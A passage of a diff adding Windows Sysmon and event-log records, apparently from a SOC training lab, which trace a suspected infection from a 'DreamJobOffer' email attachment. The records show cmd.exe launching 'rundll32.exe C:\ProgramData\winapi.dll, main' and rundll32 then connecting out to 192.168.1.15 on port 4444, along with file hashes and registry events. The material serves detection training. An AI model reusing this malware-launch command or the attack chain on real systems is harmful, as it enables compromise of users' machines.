+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.181Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.555Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "\"C:\\Windows\\System32\\cmd.exe\" /c rundll32.exe C:\\ProgramData\\winapi.dll, main"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147181
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "wLdrD58BVHIyl_Vz93x2",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.250\nProcessGuid: {7d905e9b-6343-6a41-7701-000000000c00}\nProcessId: 6572\nImage: C:\\Windows\\System32\\rundll32.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows host process (Rundll32)\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: RUNDLL32.EXE\nCommandLine: rundll32.exe  C:\\ProgramData\\winapi.dll, main\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=F68AF942FD7CCC0E7BAB1A2335D2AD26,SHA256=11064E9EDC605BD5B0C0A505538A0D5FD7DE53883AF342F091687CAE8628ACD0,IMPHASH=F27A7FC3A53E74F45BE370131953896A\nParentProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nParentProcessId: 1960\nParentImage: C:\\Windows\\System32\\cmd.exe\nParentCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c rundll32.exe C:\\ProgramData\\winapi.dll, main\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.250\nProcessGuid: {7d905e9b-6343-6a41-7701-000000000c00}\nProcessId: 6572\nImage: C:\\Windows\\System32\\rundll32.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows host process (Rundll32)\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: RUNDLL32.EXE\nCommandLine: rundll32.exe  C:\\ProgramData\\winapi.dll, main\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=F68AF942FD7CCC0E7BAB1A2335D2AD26,SHA256=11064E9EDC605BD5B0C0A505538A0D5FD7DE53883AF342F091687CAE8628ACD0,IMPHASH=F27A7FC3A53E74F45BE370131953896A\nParentProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nParentProcessId: 1960\nParentImage: C:\\Windows\\System32\\cmd.exe\nParentCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c rundll32.exe C:\\ProgramData\\winapi.dll, main\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\rundll32.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.251Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.555Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "rundll32.exe  C:\\ProgramData\\winapi.dll, main"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147251
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "ybdrD58BVHIyl_Vz93x8",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.262\nProcessGuid: {7d905e9b-6343-6a41-7801-000000000c00}\nProcessId: 4476\nImage: C:\\Windows\\System32\\rundll32.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows host process (Rundll32)\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: RUNDLL32.EXE\nCommandLine: rundll32.exe\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=F68AF942FD7CCC0E7BAB1A2335D2AD26,SHA256=11064E9EDC605BD5B0C0A505538A0D5FD7DE53883AF342F091687CAE8628ACD0,IMPHASH=F27A7FC3A53E74F45BE370131953896A\nParentProcessGuid: {7d905e9b-6343-6a41-7701-000000000c00}\nParentProcessId: 6572\nParentImage: C:\\Windows\\System32\\rundll32.exe\nParentCommandLine: rundll32.exe  C:\\ProgramData\\winapi.dll, main\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.262\nProcessGuid: {7d905e9b-6343-6a41-7801-000000000c00}\nProcessId: 4476\nImage: C:\\Windows\\System32\\rundll32.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows host process (Rundll32)\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: RUNDLL32.EXE\nCommandLine: rundll32.exe\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=F68AF942FD7CCC0E7BAB1A2335D2AD26,SHA256=11064E9EDC605BD5B0C0A505538A0D5FD7DE53883AF342F091687CAE8628ACD0,IMPHASH=F27A7FC3A53E74F45BE370131953896A\nParentProcessGuid: {7d905e9b-6343-6a41-7701-000000000c00}\nParentProcessId: 6572\nParentImage: C:\\Windows\\System32\\rundll32.exe\nParentCommandLine: rundll32.exe  C:\\ProgramData\\winapi.dll, main\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\rundll32.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\rundll32.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.264Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.555Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "rundll32.exe"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147264
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "x7drD58BVHIyl_Vz93x8",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.254\nProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nProcessId: 1960\nImage: C:\\Windows\\System32\\cmd.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.254\nProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nProcessId: 1960\nImage: C:\\Windows\\System32\\cmd.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.268Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.555Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147268
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "yrdrD58BVHIyl_Vz-3xn",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Network connection detected:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.353\nProcessGuid: {7d905e9b-6343-6a41-7801-000000000c00}\nProcessId: 4476\nImage: C:\\Windows\\System32\\rundll32.exe\nUser: NAL\\usr_01\nProtocol: tcp\nInitiated: true\nSourceIsIpv6: false\nSourceIp: 192.168.10.100\nSourceHostname: HN-IT-WS01.nal.local\nSourcePort: 50005\nSourcePortName: -\nDestinationIsIpv6: false\nDestinationIp: 192.168.1.15\nDestinationHostname: -\nDestinationPort: 4444\nDestinationPortName: -"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Network connection detected:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.353\nProcessGuid: {7d905e9b-6343-6a41-7801-000000000c00}\nProcessId: 4476\nImage: C:\\Windows\\System32\\rundll32.exe\nUser: NAL\\usr_01\nProtocol: tcp\nInitiated: true\nSourceIsIpv6: false\nSourceIp: 192.168.10.100\nSourceHostname: HN-IT-WS01.nal.local\nSourcePort: 50005\nSourcePortName: -\nDestinationIsIpv6: false\nDestinationIp: 192.168.1.15\nDestinationHostname: -\nDestinationPort: 4444\nDestinationPortName: -"
+          ],
+          "winlog.event_id": [
+            "3"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\rundll32.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Network connection detected (rule: NetworkConnect)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:08.476Z"
+          ],
+          "event.code": [
+            "3"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:09.559Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670148476
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "y7dsD58BVHIyl_VzB3zh",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "An account was successfully logged on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Information:\n\tLogon Type:\t\t3\n\tRestricted Admin Mode:\t-\n\tVirtual Account:\t\tNo\n\tElevated Token:\t\tYes\n\nImpersonation Level:\t\tImpersonation\n\nNew Logon:\n\tSecurity ID:\t\tS-1-5-18\n\tAccount Name:\t\tDC01$\n\tAccount Domain:\t\tNAL.LOCAL\n\tLogon ID:\t\t0xE5270\n\tLinked Logon ID:\t\t0x0\n\tNetwork Account Name:\t-\n\tNetwork Account Domain:\t-\n\tLogon GUID:\t\t{85ea2f25-4db4-27df-634e-7cebaffd4572}\n\nProcess Information:\n\tProcess ID:\t\t0x0\n\tProcess Name:\t\t-\n\nNetwork Information:\n\tWorkstation Name:\t-\n\tSource Network Address:\t::1\n\tSource Port:\t\t49827\n\nDetailed Authentication Information:\n\tLogon Process:\t\tKerberos\n\tAuthentication Package:\tKerberos\n\tTransited Services:\t-\n\tPackage Name (NTLM only):\t-\n\tKey Length:\t\t0\n\nThis event is generated when a logon session is created. It is generated on the computer that was accessed.\n\nThe subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.\n\nThe logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).\n\nThe New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.\n\nThe network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.\n\nThe impersonation level field indicates the extent to which a process in the logon session can impersonate.\n\nThe authentication information fields provide detailed information about this specific logon request.\n\t- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.\n\t- Transited services indicate which intermediate services have participated in this logon request.\n\t- Package name indicates which sub-protocol was used among the NTLM protocols.\n\t- Key length indicates the length of the generated session key. This will be 0 if no session key was requested."
+          ],
+          "message": [
+            "An account was successfully logged on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Information:\n\tLogon Type:\t\t3\n\tRestricted Admin Mode:\t-\n\tVirtual Account:\t\tNo\n\tElevated Token:\t\tYes\n\nImpersonation Level:\t\tImpersonation\n\nNew Logon:\n\tSecurity ID:\t\tS-1-5-18\n\tAccount Name:\t\tDC01$\n\tAccount Domain:\t\tNAL.LOCAL\n\tLogon ID:\t\t0xE5270\n\tLinked Logon ID:\t\t0x0\n\tNetwork Account Name:\t-\n\tNetwork Account Domain:\t-\n\tLogon GUID:\t\t{85ea2f25-4db4-27df-634e-7cebaffd4572}\n\nProcess Information:\n\tProcess ID:\t\t0x0\n\tProcess Name:\t\t-\n\nNetwork Information:\n\tWorkstation Name:\t-\n\tSource Network Address:\t::1\n\tSource Port:\t\t49827\n\nDetailed Authentication Information:\n\tLogon Process:\t\tKerberos\n\tAuthentication Package:\tKerberos\n\tTransited Services:\t-\n\tPackage Name (NTLM only):\t-\n\tKey Length:\t\t0\n\nThis event is generated when a logon session is created. It is generated on the computer that was accessed.\n\nThe subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.\n\nThe logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).\n\nThe New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.\n\nThe network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.\n\nThe impersonation level field indicates the extent to which a process in the logon session can impersonate.\n\nThe authentication information fields provide detailed information about this specific logon request.\n\t- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.\n\t- Transited services indicate which intermediate services have participated in this logon request.\n\t- Package name indicates which sub-protocol was used among the NTLM protocols.\n\t- Key length indicates the length of the generated session key. This will be 0 if no session key was requested."
+          ],
+          "winlog.event_id": [
+            "4624"
+          ],
+          "host.ip": [
+            "fe80::e56e:f8b9:68b6:ff5d",
+            "192.168.10.10"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Logon"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:11.517Z"
+          ],
+          "event.code": [
+            "4624"
+          ],
+          "agent.id": [
+            "7e72df2b-3b03-4cf7-9c54-04857c27d624"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:12.747Z"
+          ],
+          "host.os.name": [
+            "Windows Server 2019 Standard"
+          ],
+          "host.name": [
+            "dc01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "c3292355-7865-4591-9ee0-0ef80d54e8d8"
+          ],
+          "event.outcome": [
+            "success"
+          ]
+        },
+        "sort": [
+          1782670151517
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "2LdsD58BVHIyl_VzInzr",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeEstimated\nDetails: QWORD (0x01dd0729-0x42d94e4f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeEstimated\nDetails: QWORD (0x01dd0729-0x42d94e4f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "1bdsD58BVHIyl_VzInzr",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeHigh\nDetails: QWORD (0x01dd0731-0xa49db64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeHigh\nDetails: QWORD (0x01dd0731-0xa49db64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.656Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "1rdsD58BVHIyl_VzInzr",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeTickCount\nDetails: QWORD (0x00000000-0x00172059)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeTickCount\nDetails: QWORD (0x00000000-0x00172059)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "0LdsD58BVHIyl_VzInzo",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeEstimated\nDetails: QWORD (0x01dd0729-0x42d94e4f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeEstimated\nDetails: QWORD (0x01dd0729-0x42d94e4f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "0bdsD58BVHIyl_VzInzo",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeConfidence\nDetails: DWORD (0x00000008)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeConfidence\nDetails: DWORD (0x00000008)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
